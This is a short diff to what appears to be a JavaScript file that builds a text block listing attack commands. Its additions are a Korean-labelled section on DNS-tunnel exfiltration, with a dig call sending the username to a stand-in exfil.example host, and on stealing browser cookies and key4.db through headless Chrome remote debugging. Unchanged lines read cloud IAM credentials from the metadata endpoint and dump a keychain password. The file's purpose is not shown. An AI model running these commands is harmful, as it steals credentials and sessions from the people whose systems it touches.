@@ -165,6 +165,10 @@
     "curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/",
     "security find-generic-password -w -s github",
     "",
+    "4) DNS 터널 은밀 유출 & 브라우저 세션·인증 DB 탈취 (v3.4.0):",
+    "dig +short $(whoami).exfil.example",
+    "chrome --headless --remote-debugging-port=9222 # key4.db / Network/Cookies",
+    "",
   ].join("\n");
 
   return [
